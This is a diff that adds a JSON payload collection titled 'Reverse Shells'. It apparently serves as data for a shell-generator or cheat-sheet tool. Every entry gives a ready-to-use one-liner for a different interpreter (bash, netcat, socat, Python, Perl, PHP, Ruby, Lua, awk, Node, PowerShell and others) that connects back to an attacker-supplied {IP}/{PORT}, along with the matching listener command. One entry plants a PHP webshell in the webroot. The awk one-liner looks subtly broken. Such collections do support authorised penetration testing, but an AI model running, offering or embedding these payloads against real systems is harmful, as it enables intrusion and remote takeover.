@@ -1,0 +1,188 @@
+{
+  "category": "Reverse Shells",
+  "entries": [
+    {
+      "id": "bash-tcp",
+      "binaries": ["bash"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Bash TCP reverse shell",
+      "commands": [
+        "bash -i >& /dev/tcp/{IP}/{PORT} 0>&1",
+        "bash -c 'bash -i >& /dev/tcp/{IP}/{PORT} 0>&1'"
+      ]
+    },
+    {
+      "id": "nc-mkfifo",
+      "binaries": ["nc", "ncat", "busybox"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Netcat with mkfifo, works with OpenBSD nc. With busybox: busybox nc {IP} {PORT} -e /bin/sh",
+      "commands": [
+        "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc {IP} {PORT} > /tmp/f"
+      ]
+    },
+    {
+      "id": "nc-e",
+      "binaries": ["nc.traditional", "ncat"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Netcat -e, GNU/traditional nc or ncat",
+      "commands": [
+        "nc -e /bin/sh {IP} {PORT}",
+        "ncat --sh-exec \"/bin/bash -i\" {IP} {PORT}"
+      ]
+    },
+    {
+      "id": "socat",
+      "binaries": ["socat"],
+      "platform": ["linux"],
+      "listener": "socat file:`tty`,raw,echo=0 TCP-LISTEN:{PORT},reuseaddr",
+      "description": "Socat full TTY reverse shell, pair with the pty listener on your box",
+      "commands": [
+        "socat TCP:{IP}:{PORT} EXEC:\"/bin/sh\",pty,stderr,setsid,sigint,sane"
+      ]
+    },
+    {
+      "id": "python-tcp",
+      "binaries": ["python", "python2", "python3"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Python TCP reverse shell",
+      "commands": [
+        "python3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"{IP}\",{PORT}));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/sh\",\"-i\"])'"
+      ]
+    },
+    {
+      "id": "python-pty",
+      "binaries": ["python", "python2", "python3"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Python PTY, upgrade an existing shell to get a TTY",
+      "commands": [
+        "python3 -c 'import pty; pty.spawn(\"/bin/bash\")'",
+        "python -c 'import pty; pty.spawn(\"/bin/sh\")'"
+      ]
+    },
+    {
+      "id": "perl-tcp",
+      "binaries": ["perl"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Perl reverse shell",
+      "commands": [
+        "perl -e 'use Socket;$i=\"{IP}\";$p={PORT};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/sh -i\")};'"
+      ]
+    },
+    {
+      "id": "perl-windows",
+      "binaries": ["perl"],
+      "platform": ["windows"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Perl reverse shell for Windows targets",
+      "commands": [
+        "perl -MIO -e '$c=new IO::Socket::INET(PeerAddr,\"{IP}:{PORT}\");STDIN->fdopen($c,r);$~->fdopen($c,w);system$_ while<>'"
+      ]
+    },
+    {
+      "id": "php-tcp",
+      "binaries": ["php"],
+      "platform": ["linux", "windows"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "PHP reverse shell one-liner",
+      "commands": [
+        "php -r '$s=fsockopen(\"{IP}\",{PORT});exec(\"/bin/sh -i <&3 >&3 2>&3\");'"
+      ]
+    },
+    {
+      "id": "php-webshell",
+      "binaries": ["php"],
+      "platform": ["linux"],
+      "description": "PHP webshell, drop into webroot and hit it over HTTP",
+      "commands": [
+        "echo '<?php system($_GET[\"cmd\"]); ?>' > /var/www/html/shell.php"
+      ]
+    },
+    {
+      "id": "ruby-tcp",
+      "binaries": ["ruby"],
+      "platform": ["linux", "windows"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Ruby reverse shell",
+      "commands": [
+        "ruby -rsocket -e 'f=TCPSocket.open(\"{IP}\",{PORT}).to_i;exec sprintf(\"/bin/sh -i <&%d >&%d 2>&%d\",f,f,f)'"
+      ]
+    },
+    {
+      "id": "lua-tcp",
+      "binaries": ["lua"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Lua reverse shell",
+      "commands": [
+        "lua -e 'require(\"socket\");require(\"os\");t=socket.tcp();t:connect(\"{IP}\",{PORT});os.execute(\"/bin/sh -i <&3 >&3 2>&3\")'"
+      ]
+    },
+    {
+      "id": "awk",
+      "binaries": ["awk", "gawk"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Awk reverse shell, good on minimal installs",
+      "commands": [
+        "awk 'BEGIN{s=\"/inet/tcp/0/{IP}/{PORT}\";while(1){do{s|& getline c;if(c){while((c|& getline)>0)print $0;& c;close(c)}}while(c!=\"exit\");close(s)}}'"
+      ]
+    },
+    {
+      "id": "node-tcp",
+      "binaries": ["node"],
+      "platform": ["linux", "windows"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Node.js reverse shell",
+      "commands": [
+        "node -e 'const net=require(\"net\"),cp=require(\"child_process\"),sh=cp.spawn(\"/bin/sh\",[]);const c=net.connect({PORT},\"{IP}\");c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c)'",
+        "node -e 'const net=require(\"net\"),cp=require(\"child_process\"),sh=cp.spawn(\"cmd.exe\",[]);const c=net.connect({PORT},\"{IP}\");c.pipe(sh.stdin);sh.stdout.pipe(c);sh.stderr.pipe(c)'"
+      ]
+    },
+    {
+      "id": "telnet-mkfifo",
+      "binaries": ["telnet"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Telnet reverse shell when nc is missing",
+      "commands": [
+        "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | telnet {IP} {PORT} > /tmp/f"
+      ]
+    },
+    {
+      "id": "powershell-tcp",
+      "binaries": ["powershell", "pwsh"],
+      "platform": ["windows"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "PowerShell TCP reverse shell",
+      "commands": [
+        "powershell -nop -c \"$client = New-Object System.Net.Sockets.TCPClient('{IP}',{PORT});$stream = $client.GetStream();[byte[]]$bytes = 0..65535|%{0};while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0){;$data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0, $i);$sendback = (iex $data 2>&1 | Out-String );$sendback2 = $sendback + 'PS ' + (pwd).Path + '> ';$sendbyte = ([text.encoding]::ASCII).GetBytes($sendback2);$stream.Write($sendbyte,0,$sendbyte.Length);$stream.Flush()};$client.Close()\""
+      ]
+    },
+    {
+      "id": "java-tcp",
+      "binaries": ["java"],
+      "platform": ["linux", "windows"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Java reverse shell, compile Runtime.java first on your box, serve the class and run it on target",
+      "commands": [
+        "java -cp . Runtime {IP} {PORT}"
+      ]
+    },
+    {
+      "id": "golang-tcp",
+      "binaries": ["go"],
+      "platform": ["linux"],
+      "listener": "nc -lvnp {PORT}",
+      "description": "Go one-liner, build and run on target",
+      "commands": [
+        "go run rev.go"
+      ]
+    }
+  ]
+}
